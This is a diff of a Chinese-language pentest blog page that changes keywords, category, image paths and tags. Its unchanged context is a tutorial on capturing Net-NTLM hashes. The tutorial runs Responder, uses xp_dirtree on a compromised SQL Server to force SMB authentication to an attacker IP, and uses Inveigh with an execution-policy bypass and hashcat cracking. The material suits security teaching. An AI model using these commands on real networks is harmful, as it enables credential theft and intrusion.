@@ -13,7 +13,7 @@
   <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
 
   
-    <meta name="keywords" content="内网渗透,域渗透,域渗透,NTLM,哈希," />
+    <meta name="keywords" content="域渗透,域渗透," />
   
 
   <script>
@@ -235,8 +235,8 @@
     
       <span>
         分类 : 
-          <a href="/categories/%E5%86%85%E7%BD%91%E6%B8%97%E9%80%8F/">
-            内网渗透
+          <a href="/categories/%E5%9F%9F%E6%B8%97%E9%80%8F/">
+            域渗透
           </a>
       </span>
     
@@ -260,22 +260,22 @@
 <p>在kali上使用Responder来捕获Net-NTLM Hash:</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">开启捕捉</span><br><span class="line">sudo responder -I eth0 -rPv</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/071/image-20220721102354000.jpg" alt="image-20220721102354000"></p>
+<p><img src="/images/notes/069/image-20220721102354000.jpg" alt="image-20220721102354000"></p>
 <p>在拿到权限的主机上执行利用xp_dirtree 发起远程文件共享服务，xp_dirtree是列出目录所有文件的一个函数：</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">EXEC master.sys.xp_dirtree &#x27;\\192.168.216.128\test.txt&#x27;,0,1;</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/071/image-20220721102354001.png" alt="image-20220721102354001"></p>
+<p><img src="/images/notes/069/image-20220721102354001.png" alt="image-20220721102354001"></p>
 <p>kali攻击机上捕捉到来自sql server这台域内主机的smb ntlm hash，尽管拥有的sql server 账户权限非常低也可以使用该xp_dirtree进行触发unc认证</p>
-<p><img src="/images/notes/071/image-20220721102354002.png" alt="image-20220721102354002"></p>
+<p><img src="/images/notes/069/image-20220721102354002.png" alt="image-20220721102354002"></p>
 <p>对于捕捉到的ntlmhash 可以使用hashcat进行爆破，取捕捉到任意一段ntlmhash 进行爆破。<br>在windows下使用 Inveigh.ps1 进行Net-ntlm hash 捕捉</p>
-<p><img src="/images/notes/071/image-20220721102354003.png" alt="image-20220721102354003"></p>
+<p><img src="/images/notes/069/image-20220721102354003.png" alt="image-20220721102354003"></p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">Set-ExecutionPolicy Bypass -Scope Process  #允许执行.ps1脚本</span><br><span class="line">Import-Module .\Inveigh.ps1 			   #导入脚本模块</span><br><span class="line">Invoke-Inveigh -ConsoleOutput Y			   #监听捕捉Net-ntlm hash 控制台输出</span><br></pre></td></tr></table></figure>
 
 <p>在爆破弱口令无果的情况下，可以根据已收集到的目标密码规律和目标信息进行一些组合生成特定的密码进行爆破。</p>
-<p><img src="/images/notes/071/image-20220721102354004.png" alt="image-20220721102354004"></p>
+<p><img src="/images/notes/069/image-20220721102354004.png" alt="image-20220721102354004"></p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">ntlm hash爆破</span><br><span class="line">sudo hashcat  -m 5600 /home/kali/Desktop/hash.txt /home/kali/Desktop/pwds.txt --force</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/071/image-20220721102354005.jpg" alt="image-20220721102354005"></p>
+<p><img src="/images/notes/069/image-20220721102354005.jpg" alt="image-20220721102354005"></p>
 
     </div>
   </div>
@@ -318,18 +318,6 @@
           <span class="span--tag">
             <a href="/tags/%E5%9F%9F%E6%B8%97%E9%80%8F/">
               #域渗透
-            </a>
-          </span>
-          
-          <span class="span--tag">
-            <a href="/tags/NTLM/">
-              #NTLM
-            </a>
-          </span>
-          
-          <span class="span--tag">
-            <a href="/tags/%E5%93%88%E5%B8%8C/">
-              #哈希
             </a>
           </span>
           
